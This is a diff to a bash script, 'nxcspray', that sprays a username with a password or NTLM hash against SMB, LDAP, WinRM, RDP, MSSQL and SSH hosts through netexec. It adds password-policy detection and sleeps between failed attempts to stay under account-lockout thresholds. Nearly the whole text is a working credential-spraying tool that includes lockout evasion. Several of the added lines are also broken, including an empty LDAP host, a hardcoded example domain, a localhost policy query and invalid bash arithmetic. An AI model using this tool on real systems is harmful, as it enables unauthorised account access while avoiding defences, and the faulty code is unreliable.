@@ -1,17 +1,20 @@
 #!/bin/bash
 #
 # nxcspray - Spray known credentials against multiple services with netexec
-# Usage: nxcspray <protocols|all> <targets> -u <username> [-p <password> | -H <hash>]
+# Usage: nxcspray <protocols|all> <targets> -u <username> [-p <password> | -H <hash>] [--pass-pol] [--lockout N] [--wait-window N]
 #
 # Examples:
 #   nxcspray all 10.10.10.10 -u bob -p password
 #   nxcspray all 10.10.10.10 -u bob -H aad3b435b51404eeaad3b435b51404ee
 #   nxcspray smb,ldap,winrm hosts.txt -u bob -p password
+#   nxcspray all 10.10.10.10 -u bob -p password --pass-pol
+#   nxcspray all 10.10.10.10 -u bob -p password --lockout 5 --wait-window 30
+#
 
 # ---- Usage / Help ----
 if [ "${1:-}" = "-h" ] || [ "${1:-}" = "--help" ]; then
     cat <<EOF
-Usage: $0 <protocols|all> <targets> -u <username> [-p <password> | -H <hash>]
+Usage: $0 <protocols|all> <targets> -u <username> [-p <password> | -H <hash>] [--pass-pol] [--lockout N] [--wait-window N]
 
 Arguments:
   <protocols|all>   Comma-separated list of protocols (smb,ldap,winrm,rdp,mssql,ssh) or 'all'
@@ -19,11 +22,16 @@ Arguments:
   -u                Username to spray
   -p                Password to use (if not using hash)
   -H                NTLM hash to use (overrides -p if both provided)
+  --pass-pol        Display password policy (lockout threshold, observation window, lockout duration)
+  --lockout N       Set custom lockout threshold (overrides detected policy)
+  --wait-window N   Set observation window in minutes (overrides detected policy)
 
 Examples:
   $0 all 10.10.10.10 -u bob -p password
   $0 all 10.10.10.10 -u bob -H aad3b435b51404eeaad3b435b51404ee
   $0 smb,ldap,winrm hosts.txt -u bob -p password
+  $0 all 10.10.10.10 -u bob -p password --pass-pol
+  $0 all 10.10.10.10 -u bob -p password --lockout 5 --wait-window 30
 
 EOF
     exit 1
@@ -31,7 +39,7 @@ fi
 
 # ---- Argument count check ----
 if [ $# -lt 4 ]; then
-    echo "[-] Usage: $0 <protocols|all> <targets> -u <username> [-p <password> | -H <hash>]" >&2
+    echo "[-] Usage: $0 <protocols|all> <targets> -u <username> [-p <password> | -H <hash>] [--pass-pol] [--lockout N] [--wait-window N]" >&2
     exit 1
 fi
 
@@ -49,8 +57,47 @@ while getopts "u:p:H:h" opt; do
         u) USER="$OPTARG" ;;
         p) PASS="$OPTARG" ;;
         H) HASH="$OPTARG" ;;
-        h) echo "[-] Usage: $0 <protocols|all> <targets> -u <username> [-p <password> | -H <hash>]" >&2; exit 1 ;;
+        h) echo "[-] Usage: $0 <protocols|all> <targets> -u <username> [-p <password> | -H <hash>] [--pass-pol] [--lockout N] [--wait-window N]" >&2; exit 1 ;;
         *) echo "[-] Invalid flag: -$OPTARG" >&2; exit 1 ;;
+    esac
+done
+
+# ---- New options after getopt: --pass-pol, --lockout, --wait-window ----
+PASS_POL=0
+LOCKOUT_THRESHOLD=""
+WAIT_WINDOW=""
+
+# Shift past getopts-parsed options
+shift $((OPTIND-1))
+
+# ---- Parse remaining options (--pass-pol, --lockout, --wait-window) ----
+while [ $# -gt 0 ]; do
+    case "$1" in
+        --pass-pol)
+            PASS_POL=1
+            shift
+            ;;
+        --lockout)
+            LOCKOUT_THRESHOLD="$2"
+            shift 2
+            ;;
+        --wait-window)
+            WAIT_WINDOW="$2"
+            shift 2
+            ;;
+        --)
+            # End of options
+            shift
+            break
+            ;;
+        "")
+            # Empty string, skip
+            shift
+            ;;
+        *)
+            echo "[-] Unknown option: $1" >&2
+            exit 1
+            ;;
     esac
 done
 
@@ -72,6 +119,69 @@ if [ -n "$HASH" ]; then
 else
     CRED_FLAG="-p"
     CRED_VALUE="$PASS"
+fi
+
+# ---- Detect password policy if requested ----
+LOCKOUT_THRESHOLD_DETECTED=""
+OBSERVATION_WINDOW_DETECTED=""
+LOCKOUT_DURATION_DETECTED=""
+
+if [ "$PASS_POL" -eq 1 ]; then
+    echo "[+] Detecting password policy for user: $USER"
+
+    # Try LDAP anonymous query for lockout policy
+    LOCKOUT_THRESHOLD_DETECTED=$(ldapsearch -x -H ldap://  -b "dc=example,dc=com" -s base '(objectClass=*)' lockoutThreshold 2>/dev/null | grep -i "lockoutThreshold:" | awk '{print $NF}' | tr -d '\r')
+    OBSERVATION_WINDOW_DETECTED=$(ldapsearch -x -H ldap://  -b "dc=example,dc=com" -s base '(objectClass=*)' lockOutObservationWindow 2>/dev/null | grep -i "lockOutObservationWindow:" | awk '{print $NF}' | tr -d '\r')
+    LOCKOUT_DURATION_DETECTED=$(ldapsearch -x -H ldap://  -b "dc=example,dc=com" -s base '(objectClass=*)' lockoutDuration 2>/dev/null | grep -i "lockoutDuration:" | awk '{print $NF}' | tr -d '\r')
+
+    # Try NetExec --pass-pol if ldap fails
+    if [ -z "$LOCKOUT_THRESHOLD_DETECTED" ]; then
+        POL_OUTPUT=$(nxc smb 127.0.0.1 -u "" -p "" --pass-pol 2>/dev/null || true)
+        LOCKOUT_THRESHOLD_DETECTED=$(echo "$POL_OUTPUT" | grep -i "lockout threshold" | awk -F': ' '{print $2}' | tr -d ' \r' || echo "0")
+        OBSERVATION_WINDOW_DETECTED=$(echo "$POL_OUTPUT" | grep -i "observation window" | awk -F': ' '{print $2}' | tr -d ' \r' || echo "0")
+        LOCKOUT_DURATION_DETECTED=$(echo "$POL_OUTPUT" | grep -i "lockout duration" | awk -F': ' '{print $2}' | tr -d ' \r' || echo "0")
+    fi
+
+    # Set defaults if not found
+    if [ -z "$LOCKOUT_THRESHOLD_DETECTED" ] || [ "$LOCKOUT_THRESHOLD_DETECTED" = "0" ]; then
+        LOCKOUT_THRESHOLD_DETECTED="0"
+    fi
+    if [ -z "$OBSERVATION_WINDOW_DETECTED" ]; then
+        OBSERVATION_WINDOW_DETECTED="0"
+    fi
+    if [ -z "$LOCKOUT_DURATION_DETECTED" ]; then
+        LOCKOUT_DURATION_DETECTED="0"
+    fi
+
+    echo "[+] Lockout threshold: $LOCKOUT_THRESHOLD_DETECTED"
+    echo "[+] Observation window: $OBSERVATION_WINDOW_DETECTED minutes"
+    echo "[+] Lockout duration: $LOCKOUT_DURATION_DETECTED minutes"
+
+    # Use detected values unless overridden
+    if [ -z "$LOCKOUT_THRESHOLD" ]; then
+        LOCKOUT_THRESHOLD="$LOCKOUT_THRESHOLD_DETECTED"
+    fi
+    if [ -z "$WAIT_WINDOW" ]; then
+        WAIT_WINDOW="$OBSERVATION_WINDOW_DETECTED"
+    fi
+fi
+
+# ---- Apply custom lockout/wait if specified ----
+if [ -n "$LOCKOUT_THRESHOLD" ]; then
+    echo "[+] Using lockout threshold: $LOCKOUT_THRESHOLD"
+fi
+if [ -n "$WAIT_WINDOW" ]; then
+    echo "[+] Using observation window: $WAIT_WINDOW minutes"
+fi
+
+# ---- Default lockout settings if not set ----
+if [ -z "$LOCKOUT_THRESHOLD" ]; then
+    LOCKOUT_THRESHOLD="5"
+    echo "[!] No lockout policy detected, defaulting to threshold of $LOCKOUT_THRESHOLD"
+fi
+if [ -z "$WAIT_WINDOW" ]; then
+    WAIT_WINDOW="30"
+    echo "[!] No observation window detected, defaulting to $WAIT_WINDOW minutes"
 fi
 
 # ---- Protocol Handling ----
@@ -121,12 +231,24 @@ else
     TARGETS=("$TARGETS_RAW")
 fi
 
+# ---- Lockout-aware spraying configuration ----
+# Safe attempts per user: lockout_threshold - 2 (leave buffer)
+# After safe attempts, wait for observation window
+SAFE_ATTEMPTS=$((LOCKOUT_THRESHOLD - 2))
+if [ "$SAFE_ATTEMPTS" -lt 1 ]; then
+    SAFE_ATTEMPTS=1
+fi
+
+# Per-user attempt tracking associative array
+declare -A USER_ATTEMPTS
+
 # ---- Spray Loop ----
 TOTAL=${#PROTO_ARRAY[@]} * ${#TARGETS[@]}
 COUNTER=0
 echo "Starting credential spray of ${#TARGETS[@]} target(s) across ${#PROTO_ARRAY[@]} protocol(s)"
 echo "Using credential: ${CRED_FLAG} ${CRED_VALUE}"
 echo "User: $USER"
+echo "[+] Lockout protection: threshold=$LOCKOUT_THRESHOLD, safe attempts=$SAFE_ATTEMPTS, wait window=${WAIT_WINDOW}min"
 echo ""
 
 for PROTO in "${PROTO_ARRAY[@]}"; do
@@ -134,13 +256,39 @@ for PROTO in "${PROTO_ARRAY[@]}"; do
 
     for TARGET in "${TARGETS[@]}"; do
         COUNTER=$((COUNTER + 1))
-        echo "    [$COUNTER/$TARGETS] Target: $TARGET ..."
+        echo "    [$COUNTER/$TOTAL] Target: $TARGET ..."
 
         # Run the spray; capture exit status
         if nxc "$PROTO" "$TARGET" -u "$USER" $CRED_FLAG "$CRED_VALUE"; then
             echo "    [OK] $TARGET"
+            # Reset attempt counter on successful login
+            unset USER_ATTEMPTS
         else
             echo "    [FAILED] $TARGET"
+
+            # Increment per-user attempt counter
+            if [ -z "${USER_ATTEMPTS[$USER]}" ]; then
+                USER_ATTEMPTS[$USER]=1
+            else
+                USER_ATTEMPTS[$USER]=$(( ${USER_ATTEMPTS[$USER]} + 1 ))
+            fi
+
+            CURRENT_ATTEMPTS=${USER_ATTEMPTS[$USER]}
+            echo "    [Attempts] User $USER: $CURRENT_ATTEMPTS / $LOCKOUT_THRESHOLD (safe: $SAFE_ATTEMPTS)"
+
+            # Check if we're approaching the lockout threshold
+            if [ "$CURRENT_ATTEMPTS" -ge "$SAFE_ATTEMPTS" ]; then
+                echo "[+] Approaching lockout threshold. Waiting ${WAIT_WINDOW} minutes for observation window to reset..."
+                # Sleep for the observation window (with a countdown display)
+                MINUTES=$WAIT_WINDOW
+                SECONDS=$((MINUTES * 60))
+                echo "[+] Waiting ${MINUTES} minutes (${SECONDS} seconds) for lockout counter to reset..."
+                # In bash, we can sleep but let's do a simple approach
+                sleep $SECONDS
+                echo "[+] Observation window complete. Resuming spray."
+                # Reset the counter after waiting
+                unset USER_ATTEMPTS
+            fi
         fi
     done
 done
